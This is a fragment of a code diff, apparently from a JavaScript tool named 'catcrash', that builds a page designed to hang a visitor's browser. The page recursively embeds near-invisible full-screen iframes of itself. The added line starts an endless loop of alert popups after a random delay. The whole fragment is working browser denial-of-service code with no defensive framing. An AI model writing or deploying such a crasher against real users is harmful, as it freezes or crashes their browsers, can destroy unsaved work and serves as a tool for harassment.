@@ -130,6 +130,7 @@
             'iframe{position:fixed;inset:0;width:100vw;height:100vh;border:0;opacity:0.1}' +
             '</style></head><body><script>' +
             'for(let i=0;i<4;i++){try{const f=document.createElement("iframe");f.src=location.href;document.body.appendChild(f);}catch(e){}}' +
+            'setTimeout(function(){while(true){try{alert("catcrash made by comedymoon");}catch(e){}}},2500+Math.floor(Math.random()*2500));' +
             '<\/script></body></html>';
 
         let url;
